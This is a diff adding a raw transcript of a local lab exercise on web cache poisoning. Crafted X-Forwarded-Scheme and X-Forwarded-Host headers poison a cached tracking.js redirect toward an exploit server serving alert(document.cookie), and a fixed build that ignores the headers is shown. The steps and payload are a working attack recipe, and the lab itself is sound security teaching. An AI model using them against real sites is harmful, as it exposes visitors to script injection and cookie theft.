@@ -1,0 +1,33 @@
+Web cache poisoning with multiple headers — raw transcript (local lab)
+
+--- STEP 1: X-Forwarded-Scheme alone (cache-buster) ---
+GET /resources/js/tracking.js?cb=1   Host: academy.lvh.me:3200
+X-Forwarded-Scheme: nothttps
+=> HTTP 302  Location: https://academy.lvh.me:3200/resources/js/tracking.js?cb=1  X-Cache: miss  Vary: -
+
+--- STEP 2: + X-Forwarded-Host (cache-buster) ---
+GET /resources/js/tracking.js?cb=2   Host: academy.lvh.me:3200
+X-Forwarded-Scheme: nothttps
+X-Forwarded-Host: example.com
+=> HTTP 302  Location: https://example.com/resources/js/tracking.js?cb=2  X-Cache: miss  Vary: -
+
+--- STEP 3: POISON the clean URL (no cache-buster) -> exploit server ---
+GET /resources/js/tracking.js   Host: academy.lvh.me:3200
+X-Forwarded-Scheme: nothttps
+X-Forwarded-Host: localhost:9444
+=> HTTP 302  Location: https://localhost:9444/resources/js/tracking.js  X-Cache: miss  Vary: -
+
+--- STEP 4: VICTIM request (clean, NO headers, same URL) ---
+GET /resources/js/tracking.js   Host: academy.lvh.me:3200
+=> HTTP 302  Location: https://localhost:9444/resources/js/tracking.js  X-Cache: hit  Vary: -
+    ^ poisoned cache served to a clean request
+
+--- STEP 5: FIXED build ignores the headers + Varys the cache ---
+GET /resources/js/tracking.js   Host: academy.lvh.me:3201
+X-Forwarded-Scheme: nothttps
+X-Forwarded-Host: localhost:9444
+=> HTTP 200  Location: -  X-Cache: hit  Vary: X-Forwarded-Host, X-Forwarded-Scheme
+    ^ no redirect -> nothing to poison
+
+--- STEP 6: exploit server payload (https://localhost:9444/resources/js/tracking.js) ---
+=> 200  body: alert(document.cookie)
